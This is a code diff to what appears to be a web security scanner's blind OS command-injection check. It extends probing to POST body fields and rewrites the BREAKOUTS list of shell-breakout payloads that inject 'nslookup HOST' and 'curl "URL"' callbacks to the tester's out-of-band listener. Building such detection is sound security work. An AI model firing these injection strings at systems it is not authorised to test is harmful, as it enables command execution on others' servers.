@@ -29,9 +29,8 @@ module Gori
       #   * runs ONLY when the project has a registered OAST listener (`opts.oob`). No listener,
       #     no payload to mint, no plan — the check is simply absent for a project that never set
       #     one up, rather than a switch to toggle.
-      #   * GET by default (a diagnostic parameter is overwhelmingly a query parameter);
-      #     `allow_unsafe` widens the method gate so a POST that still carries the name on the
-      #     query string is probed. Body slots are not read.
+      #   * GET by default; `allow_unsafe` widens the method gate to a POST, whose form or JSON
+      #     fields are read like the query (`<form method=post><input name=ip>`).
       #   * the parameter NAME must be one of the conventional command / diagnostic names
       #     (`cmd`, `ping`, `host`, `nslookup`, …). Command-injection values are arbitrary text
       #     (a hostname, a filename, a flag), so — unlike SSRF — there is no value SHAPE to gate
@@ -58,21 +57,21 @@ module Gori
         # the payload itself); `URL` is the fetchable form (`payload` if it already has `://`,
         # else `http://#{payload}`). Concatenated AFTER the parameter's original value so a
         # legitimate leading command (`ping <value>`) still parses and the shell then reaches
-        # ours. Each fragment leads with a DIFFERENT metacharacter so that whichever one the
-        # target's shell honours triggers the SAME callback — attributed by token regardless of
-        # which separator fired, so packing several into one value is what makes this a
-        # single-request check. `nslookup` covers DNS-capable providers (Linux/macOS/Windows);
-        # `curl "URL"` is what uniquely confirms webhook.site/postbin/custom-http, whose nonce
-        # lives in the path or query. Double-quoted so a custom-http `?oid=`/`&oid=` does not
-        # background in the shell. The backtick / `$()` forms stay Unix-only nslookup; they land
-        # as harmless literals on a Windows shell that ignores them.
+        # ours. The value has to PARSE wherever it lands, since a shell runs nothing of a line it
+        # cannot read. So every fragment holds an even number of either quote: the first is for a value
+        # outside quotes, the second closes a double quote and opens it again, the third does so with a
+        # single one, and the newline stands outside all of them. No `#` hides the rest, since that
+        # would take the `)` of a surrounding `$(…)` along. Every one triggers the SAME callback, attributed by token, which is
+        # what makes this a single-request check. `nslookup` covers DNS-capable providers
+        # (Linux/macOS/Windows); `curl "URL"` is what uniquely confirms webhook.site/postbin/
+        # custom-http, whose nonce lives in the path or query. Double-quoted so a custom-http
+        # `?oid=`/`&oid=` does not background in the shell. Windows' `cmd` runs the first fragment's
+        # chain. The backticks and `$()` run inside double quotes too, and need none of `;`, `|` and `&`.
         BREAKOUTS = [
-          ";nslookup HOST;curl \"URL\";",    # sh/bash sequential
-          "|nslookup HOST",                  # pipe
-          "&nslookup HOST&curl \"URL\"&",    # background / Windows `cmd` chain
-          "`nslookup HOST`",                 # backtick command substitution
-          "$(nslookup HOST)",                # $() command substitution
-          "\nnslookup HOST\ncurl \"URL\"\n", # newline (argument / script injection)
+          "|nslookup HOST&nslookup HOST&curl \"URL\"&: `nslookup HOST`$(nslookup HOST) ",
+          "\";nslookup HOST;curl \"URL\";: \" ",
+          "';nslookup HOST;curl \"URL\";: '",
+          "\nnslookup HOST\n: ",
         ]
 
         def info : RuleInfo
@@ -107,13 +106,15 @@ module Gori
           # `encode_value` did — see `inject_value`.
           change = InsertionPoints::Change.new(replace: inject_value(slot.value.scrub, payload))
           request = InsertionPoints.build(detail, [{slot, change}])
+          # As in `SsrfOast`: a body captured over HTTP/2 may carry no Content-Length.
+          request = Fuzz::ContentLength.sync(request, true) unless slot.loc.query?
           candidate = OutOfBand::Candidate.new(
             token: token, payload: payload, session_id: session_id,
             code: "cmd_injection_oast",
             title: "Blind OS command injection (server executed an injected command)",
             severity: Store::Severity::Critical,
             evidence: "param `#{slot.name}` injected with an OS-command OAST payload"[0, 120])
-          Plan.new(request, [Param.new("query", slot.name, token)],
+          Plan.new(request, [Param.new(slot.loc.label, slot.name, token)],
             key_string(detail, surface, slot), oob: [candidate])
         end
 
@@ -146,16 +147,16 @@ module Gori
           end
         end
 
-        # Shared gate for plan + dedup_key: the enumerated QUERY surface and the FIRST query slot
-        # whose name is a conventional command/diagnostic parameter with a non-empty value. Both
-        # paths funnel here so they cannot drift (the equivalence-spec invariant). Only the query
-        # string is probed — body slots are not read.
+        # Shared gate for plan + dedup_key: the enumerated surface and the FIRST slot whose name is a
+        # conventional command/diagnostic parameter with a non-empty value. Both paths funnel here so
+        # they cannot drift (the equivalence-spec invariant). Only a complete, unencoded body is read.
         private def gate(detail : Store::FlowDetail, opts : Options) : {InsertionPoints::Surface, InsertionPoints::Slot}?
           method, _, malformed = Proxy::Codec::Http1.parse_request_line(detail.request_head)
           return nil if malformed || !method_allowed?(method.upcase, opts)
-          surface = InsertionPoints.enumerate(detail, opts, [Miner::Location::Query]) || return nil
+          locations = InsertionPoints.body_eligible?(detail) ? InsertionPoints::DEFAULT_LOCATIONS : [Miner::Location::Query]
+          surface = InsertionPoints.enumerate(detail, opts, locations) || return nil
           slot = surface.slots.find do |s|
-            !s.raw_value.empty? && CMD_PARAMS.includes?(s.name.scrub.downcase)
+            !s.raw_value.empty? && CMD_PARAMS.includes?(s.key.scrub.downcase)
           end
           slot ? {surface, slot} : nil
         end
